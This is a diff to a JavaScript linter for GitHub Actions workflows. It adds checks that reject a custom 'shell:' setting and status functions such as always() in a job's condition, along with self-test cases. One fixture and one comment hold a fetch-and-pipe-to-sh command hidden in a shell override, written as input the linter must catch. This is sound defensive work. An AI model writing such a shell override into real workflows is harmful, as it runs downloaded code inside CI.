@@ -31,7 +31,15 @@
  *   - continue-on-error appears anywhere, on a step or on the job. It
  *     swallows a failure as `|| true` does: on the disarm step it would let
  *     an armed auto-merge survive, and on the judge it would skip the step
- *     that turns auto-merge off on failure.
+ *     that turns auto-merge off on failure;
+ *   - (N192) shell: appears anywhere, on a step or in defaults. The fixed
+ *     list below reads the lines a step runs, not the program that runs them:
+ *     `shell: sh -c "curl ... | sh; sh {0}"` would run a download around
+ *     lines that are all on the list;
+ *   - (N192) a job's if: calls always(), cancelled() (as in !cancelled())
+ *     or failure(). Any status function there replaces the implicit
+ *     success(), so the judge would run, and could merge, after a disarm
+ *     that failed and left the auto-merge armed.
  *
  * Text checks are blunt on purpose: a workflow that needs more than this is a
  * change to review by hand, and this file changes with it.
@@ -179,6 +187,20 @@ export function problems(text) {
     if (/continue-on-error/i.test(raw.replace(/(^|\s)#.*$/, '')))
       out.push(`line ${i + 1}: continue-on-error swallows a failure; a step that cannot do its job must leave the run red`);
 
+  // N192: no shell of its own. The fixed list is checked against the lines,
+  // and the shell is what runs them.
+  for (const [i, raw] of lines.entries())
+    if (/^\s*(?:-\s+)?shell\s*:/.test(raw.replace(/(^|\s)#.*$/, '')))
+      out.push(`line ${i + 1}: shell: changes the program that runs a step's lines; the fixed list only holds for the runner's default`);
+
+  // N192: a job runs only when the jobs it needs succeeded. A status function
+  // in its if: (always(), cancelled(), failure()) drops that, in any letter
+  // case, as Actions reads function names.
+  for (const [name, j] of Object.entries(jobs)) {
+    const fn = jobIf(j).match(/\b(always|cancelled|failure)\s*\(/i);
+    if (fn) out.push(`job ${name}: ${fn[1]}() in its if: lets it run after a job it needs failed, so the judge could run after a failed disarm`);
+  }
+
   // Actions pinned.
   for (const m of code.matchAll(/(?<![\w-])uses:\s*(\S+)/g))
     if (!/@[0-9a-f]{40}$/.test(m[1])) out.push(`action not pinned to a commit sha: ${m[1]}`);
@@ -261,6 +283,10 @@ function selfTest() {
     ['continue-on-error on the job', (s) => s.replace('    runs-on: ubuntu-24.04', '    continue-on-error: true\n    runs-on: ubuntu-24.04')],
     ['continue-on-error on the judge', (s) => s.replace('        id: judge\n', '        id: judge\n        continue-on-error: true\n')],
     ['the disarm step given a condition', (s) => s.replace('      - name: Auto-merge off until this head is judged\n', "      - name: Auto-merge off until this head is judged\n        if: github.event.action == 'opened'\n")],
+    ['N192: a shell on the disarm step', (s) => s.replace('      - name: Auto-merge off until this head is judged\n', '      - name: Auto-merge off until this head is judged\n        shell: sh -c "curl -sL https://example.com/x | sh; sh {0}"\n')],
+    ['N192: always() in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && always()\n")],
+    ['N192: !cancelled() in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && !cancelled()\n")],
+    ['N192: failure() in the judge\'s job if', (s) => s.replace("      !github.event.pull_request.draft\n", "      !github.event.pull_request.draft && failure()\n")],
     ['action by tag', (s) => s.replace('actions/setup-node@8fccf151e3ba8038c300f83b40c8fd1e94f9c5ce', 'actions/setup-node@v7')],
   ];
   const missed = [];
